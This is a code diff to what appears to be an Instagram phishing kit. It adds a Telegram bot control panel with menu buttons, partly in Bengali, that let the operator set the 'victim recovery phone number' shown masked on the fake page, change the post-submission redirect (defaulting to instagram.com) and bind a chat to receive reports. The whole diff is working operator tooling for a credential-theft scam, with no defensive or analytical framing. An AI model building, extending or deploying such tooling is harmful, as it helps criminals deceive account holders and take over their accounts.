@@ -60,6 +60,7 @@ def save_config(cfg: dict) -> None:
 
 CONFIG = load_config()
 STATE_LOCK = threading.Lock()
+PENDING_ACTIONS: dict[str, str] = {}
 
 
 def is_valid_url(url: str) -> bool:
@@ -68,6 +69,14 @@ def is_valid_url(url: str) -> bool:
         return parsed.scheme in ("http", "https") and bool(parsed.netloc)
     except Exception:
         return False
+
+
+def normalize_phone(raw_phone: str) -> str | None:
+    cleaned = (raw_phone or "").strip()
+    digits_only = "".join(ch for ch in cleaned if ch.isdigit())
+    if len(digits_only) < 6:
+        return None
+    return cleaned if cleaned.startswith("+") else f"+{digits_only}"
 
 
 def get_client_ip(req) -> str:
@@ -102,18 +111,32 @@ def tg_api_url(token: str, method: str) -> str:
     return f"https://api.telegram.org/bot{token}/{method}"
 
 
-def send_tg_message(token: str, chat_id: str, text: str) -> bool:
+def build_control_keyboard() -> dict:
+    return {
+        "keyboard": [
+            [{"text": "📱 Set Number"}, {"text": "🔗 Set Redirect"}],
+            [{"text": "📊 Status"}, {"text": "📌 Bind Chat"}],
+        ],
+        "resize_keyboard": True,
+        "one_time_keyboard": False,
+    }
+
+
+def send_tg_message(token: str, chat_id: str, text: str, reply_markup: dict | None = None) -> bool:
     if not token or not chat_id:
         return False
+    payload = {
+        "chat_id": chat_id,
+        "text": text,
+        "parse_mode": "HTML",
+        "disable_web_page_preview": True,
+    }
+    if reply_markup is not None:
+        payload["reply_markup"] = reply_markup
     try:
         resp = requests.post(
             tg_api_url(token, "sendMessage"),
-            json={
-                "chat_id": chat_id,
-                "text": text,
-                "parse_mode": "HTML",
-                "disable_web_page_preview": True,
-            },
+            json=payload,
             timeout=10,
         )
         return resp.status_code == 200
@@ -299,6 +322,55 @@ def api_submit():
     return jsonify({"ok": True, "redirect_url": redirect_url})
 
 
+def _apply_phone_update(token: str, chat_id: str, raw_phone: str) -> None:
+    formatted_phone = normalize_phone(raw_phone)
+    if not formatted_phone:
+        send_tg_message(
+            token,
+            chat_id,
+            "⚠️ সঠিক নম্বর দিন (যেমন: <code>+8801712345678</code>) অথবা আবার <b>📱 Set Number</b> চাপুন।",
+            reply_markup=build_control_keyboard(),
+        )
+        return
+
+    with STATE_LOCK:
+        CONFIG["recovery_phone"] = formatted_phone
+        PENDING_ACTIONS.pop(chat_id, None)
+        save_config(CONFIG)
+
+    send_tg_message(
+        token,
+        chat_id,
+        f"✅ রিকভারি ফোন নম্বর সেট হয়েছে: <code>{html.escape(formatted_phone)}</code>\n"
+        f"• <b>Page Display:</b> <code>{html.escape(mask_phone_number(formatted_phone))}</code>",
+        reply_markup=build_control_keyboard(),
+    )
+
+
+def _apply_redirect_update(token: str, chat_id: str, raw_url: str) -> None:
+    new_url = (raw_url or "").strip()
+    if not is_valid_url(new_url):
+        send_tg_message(
+            token,
+            chat_id,
+            "⚠️ সঠিক <code>http://</code> বা <code>https://</code> লিংক দিন (যেমন: <code>https://example.com</code>)।",
+            reply_markup=build_control_keyboard(),
+        )
+        return
+
+    with STATE_LOCK:
+        CONFIG["redirect_url"] = new_url
+        PENDING_ACTIONS.pop(chat_id, None)
+        save_config(CONFIG)
+
+    send_tg_message(
+        token,
+        chat_id,
+        f"✅ Redirect URL আপডেট হয়েছে:\n<code>{html.escape(new_url)}</code>",
+        reply_markup=build_control_keyboard(),
+    )
+
+
 def bot_polling_loop() -> None:
     offset = 0
     while True:
@@ -334,8 +406,11 @@ def bot_polling_loop() -> None:
                 if admin_id and chat_id != admin_id:
                     continue
 
-                if text.startswith("/start") or text.startswith("/help"):
+                lower_cmd = text.lower()
+
+                if lower_cmd.startswith("/start") or lower_cmd.startswith("/help") or text in ("📋 Menu", "/menu"):
                     with STATE_LOCK:
+                        PENDING_ACTIONS.pop(chat_id, None)
                         cur_redir = CONFIG.get("redirect_url", "https://www.instagram.com")
                         cur_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
                     help_msg = (
@@ -344,16 +419,17 @@ def bot_polling_loop() -> None:
                         f"• <b>Status:</b> Active\n"
                         f"• <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
                         f"• <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>\n\n"
-                        "<b>Commands:</b>\n"
-                        "• <code>/status</code> — View current settings\n"
-                        "• <code>/setphone &lt;number&gt;</code> — Set victim recovery phone number\n"
-                        "• <code>/setredirect &lt;url&gt;</code> — Update redirect URL\n"
-                        "• <code>/setchat</code> — Bind this chat as admin report target"
+                        "<b>নিচের মেনু বা কমান্ড ব্যবহার করুন:</b>\n"
+                        "• <b>📱 Set Number</b> বা <code>/setphone</code> — রিকভারি ফোন নম্বর সেট করুন\n"
+                        "• <b>🔗 Set Redirect</b> বা <code>/setredirect</code> — রিডাইরেক্ট লিংক সেট করুন\n"
+                        "• <b>📊 Status</b> বা <code>/status</code> — বর্তমান সেটিংস দেখুন\n"
+                        "• <b>📌 Bind Chat</b> বা <code>/setchat</code> — এই চ্যাটকে রিপোর্ট চ্যাট হিসেবে সেট করুন"
                     )
-                    send_tg_message(token, chat_id, help_msg)
+                    send_tg_message(token, chat_id, help_msg, reply_markup=build_control_keyboard())
 
-                elif text.startswith("/status"):
+                elif lower_cmd.startswith("/status") or text == "📊 Status":
                     with STATE_LOCK:
+                        PENDING_ACTIONS.pop(chat_id, None)
                         cur_redir = CONFIG.get("redirect_url", "https://www.instagram.com")
                         cur_admin = CONFIG.get("admin_chat_id", "") or "Not set"
                         cur_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
@@ -364,58 +440,58 @@ def bot_polling_loop() -> None:
                         f"• <b>Admin Chat ID:</b> <code>{html.escape(cur_admin)}</code>\n"
                         f"• <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
                         f"• <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>",
+                        reply_markup=build_control_keyboard(),
                     )
 
-                elif text.startswith("/setphone"):
+                elif lower_cmd.startswith("/setphone") or text == "📱 Set Number":
                     parts = text.split(maxsplit=1)
-                    raw_phone = parts[1].strip() if len(parts) > 1 else ""
-                    digits_only = "".join(ch for ch in raw_phone if ch.isdigit())
-                    if len(digits_only) < 6:
-                        send_tg_message(
-                            token,
-                            chat_id,
-                            "⚠️ Usage: <code>/setphone +8801712345678</code>",
-                        )
+                    if len(parts) > 1 and parts[1].strip():
+                        _apply_phone_update(token, chat_id, parts[1].strip())
                     else:
-                        formatted_phone = raw_phone if raw_phone.startswith("+") else f"+{digits_only}"
                         with STATE_LOCK:
-                            CONFIG["recovery_phone"] = formatted_phone
-                            save_config(CONFIG)
+                            PENDING_ACTIONS[chat_id] = "awaiting_phone"
                         send_tg_message(
                             token,
                             chat_id,
-                            f"✅ Recovery phone updated to <code>{html.escape(formatted_phone)}</code>\n"
-                            f"Masked preview: <code>{html.escape(mask_phone_number(formatted_phone))}</code>",
+                            "📱 <b>এখন নাম্বার দেন</b>\n"
+                            "ভিকটিমের রিকভারি ফোন নম্বরটি লিখে পাঠান (যেমন: <code>+8801712345678</code>)।",
+                            reply_markup=build_control_keyboard(),
                         )
 
-                elif text.startswith("/setredirect"):
+                elif lower_cmd.startswith("/setredirect") or text == "🔗 Set Redirect":
                     parts = text.split(maxsplit=1)
-                    if len(parts) < 2 or not is_valid_url(parts[1]):
-                        send_tg_message(
-                            token,
-                            chat_id,
-                            "⚠️ Usage: <code>/setredirect https://example.com</code>",
-                        )
+                    if len(parts) > 1 and parts[1].strip():
+                        _apply_redirect_update(token, chat_id, parts[1].strip())
                     else:
-                        new_url = parts[1].strip()
                         with STATE_LOCK:
-                            CONFIG["redirect_url"] = new_url
-                            save_config(CONFIG)
+                            PENDING_ACTIONS[chat_id] = "awaiting_redirect"
                         send_tg_message(
                             token,
                             chat_id,
-                            f"✅ Redirect URL updated to:\n<code>{html.escape(new_url)}</code>",
+                            "🔗 <b>এখন Redirect URL দেন</b>\n"
+                            "সম্পূর্ণ লিংক লিখে পাঠান (যেমন: <code>https://www.instagram.com</code>)।",
+                            reply_markup=build_control_keyboard(),
                         )
 
-                elif text.startswith("/setchat"):
+                elif lower_cmd.startswith("/setchat") or text == "📌 Bind Chat":
                     with STATE_LOCK:
                         CONFIG["admin_chat_id"] = chat_id
+                        PENDING_ACTIONS.pop(chat_id, None)
                         save_config(CONFIG)
                     send_tg_message(
                         token,
                         chat_id,
                         f"✅ Admin report chat bound to <code>{html.escape(chat_id)}</code>.",
+                        reply_markup=build_control_keyboard(),
                     )
+
+                else:
+                    with STATE_LOCK:
+                        pending = PENDING_ACTIONS.get(chat_id)
+                    if pending == "awaiting_phone":
+                        _apply_phone_update(token, chat_id, text)
+                    elif pending == "awaiting_redirect":
+                        _apply_redirect_update(token, chat_id, text)
 
         except Exception:
             threading.Event().wait(4)
